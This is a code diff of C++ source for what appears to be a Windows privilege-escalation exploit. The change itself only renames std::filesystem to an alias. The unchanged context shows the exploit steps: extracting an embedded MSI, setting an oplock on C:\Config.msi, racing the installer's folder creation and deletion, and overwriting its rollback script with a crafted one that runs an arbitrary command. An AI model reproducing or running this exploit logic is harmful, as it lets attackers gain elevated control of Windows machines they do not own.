@@ -13,6 +13,7 @@ import offwinlib;
 
 using namespace std::chrono_literals;
 using namespace std::string_literals;
+namespace fs = std::filesystem;
 
 static void print_usage()
 {
@@ -38,7 +39,7 @@ int wmain(int argc, wchar_t* argv[])
 
 		const auto& command = args[1];
 
-		auto msi_path = std::wstring{std::filesystem::temp_directory_path()} + owl::misc::generate_uuid() + L".msi";
+		auto msi_path = std::wstring{fs::temp_directory_path()} + owl::misc::generate_uuid() + L".msi";
 		std::wcout << std::format(L"[*] Extracting installer to {}...", msi_path) << std::endl;
 		auto msi_data = owl::resource::get_resource(IDR_RCDATA1);
 		std::ofstream msi_file{msi_path, std::ios::binary};
@@ -48,7 +49,7 @@ int wmain(int argc, wchar_t* argv[])
 
 		auto installer_folder_path = LR"(C:\Config.msi)"s;
 		std::wcout << std::format(L"[*] Creating {} and setting oplock...", installer_folder_path) << std::endl;
-		std::filesystem::create_directory(installer_folder_path);
+		fs::create_directory(installer_folder_path);
 		auto oplock = owl::oplock::Oplock::set_oplock(installer_folder_path, 0, false, GENERIC_READ | DELETE, true);
 		std::wcout << L"[+] Folder created and oplock set." << std::endl;
 
@@ -77,17 +78,17 @@ int wmain(int argc, wchar_t* argv[])
 		owl::misc::loop_with_timeout(2s, [&]()
 			{
 				std::error_code e;
-				return std::filesystem::exists(installer_folder_path, e);
+				return fs::exists(installer_folder_path, e);
 			});
 		owl::misc::loop_with_timeout(2s, [&]()
 			{
 				std::error_code e;
-				return !std::filesystem::exists(installer_folder_path, e);
+				return !fs::exists(installer_folder_path, e);
 			});
 		owl::misc::loop_with_timeout(2s, [&]()
 			{
 				std::error_code e;
-				return std::filesystem::exists(installer_folder_path, e);
+				return fs::exists(installer_folder_path, e);
 			});
 
 		oplock.release();
@@ -95,13 +96,13 @@ int wmain(int argc, wchar_t* argv[])
 		owl::misc::loop_with_timeout(2s, [&]()
 			{
 				std::error_code e;
-				return std::filesystem::create_directory(installer_folder_path, e);
+				return fs::create_directory(installer_folder_path, e);
 			});
 
 		std::wstring rbs_path;
 		owl::misc::loop_with_timeout(2s, [&]()
 			{
-				for (const auto& entry : std::filesystem::directory_iterator{installer_folder_path})
+				for (const auto& entry : fs::directory_iterator{installer_folder_path})
 				{
 					if (entry.path().extension() == L".rbs" && entry.file_size() > 0)
 					{
@@ -114,7 +115,7 @@ int wmain(int argc, wchar_t* argv[])
 
 		auto new_path_2 = owl::misc::move_to_temp_dir(wil::open_file(installer_folder_path.c_str(), GENERIC_READ | DELETE, 0, FILE_FLAG_BACKUP_SEMANTICS).get());
 
-		std::filesystem::create_directory(installer_folder_path);
+		fs::create_directory(installer_folder_path);
 		auto rbs = owl::misc::build_rbs(L"Whatever", command);
 		std::ofstream rbs_file{rbs_path, std::ios::binary};
 		rbs_file.write(reinterpret_cast<const char*>(rbs.data()), rbs.size());
